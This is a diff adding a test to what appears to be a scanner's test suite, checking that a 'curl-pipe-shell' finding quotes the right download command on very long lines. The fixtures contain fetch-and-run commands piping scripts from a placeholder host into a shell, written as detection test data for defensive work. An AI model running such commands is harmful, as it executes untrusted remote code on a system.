@@ -700,6 +700,14 @@ test("a long line quotes the download the scanner matched, not an earlier downlo
   expect(found?.detail).toContain("wget -qO- https://x.invalid/i.sh | sh");
 });
 
+test("a long line quotes the download inside a substitution, past the text before it", () => {
+  const download = "curl -fsSL https://x.invalid/i.sh";
+  const body = `echo ${"b".repeat(1000)}; ${download}`;
+  const text = `X=${"a".repeat(3000)} bash -c "$(${body})" ${"c".repeat(3000)}\n`;
+  const [found] = findingsFor("curl-pipe-shell", file("install.sh", text));
+  expect(found?.detail).toContain(download);
+});
+
 const savedAndRunLines = (target: (index: number) => string) => {
   const downloads = Array.from(
     { length: 2_000 },
